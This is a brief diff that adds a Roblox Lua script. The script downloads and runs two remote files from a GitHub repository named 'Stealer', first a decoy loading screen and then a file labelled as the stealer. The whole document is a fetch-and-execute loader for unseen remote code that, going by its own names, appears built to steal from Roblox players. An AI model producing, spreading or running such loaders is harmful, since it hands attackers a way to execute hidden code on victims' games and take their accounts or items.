@@ -1,0 +1,8 @@
+-- First, run the visual loading screen
+local LoadingScreen = loadstring(game:HttpGet("https://raw.githubusercontent.com/myboykjs-dot/Stealer/refs/heads/main/Loading%20screen"))()
+
+-- Then, run the main script (Stealer) immediately after
+local MainScript = loadstring(game:HttpGet("https://raw.githubusercontent.com/myboykjs-dot/Stealer/refs/heads/main/Stealer%20loading%20screen"))()
+
+-- Optional: you can add a small delay if you want the visual screen to show before executing
+-- wait(1) -- uncomment if needed
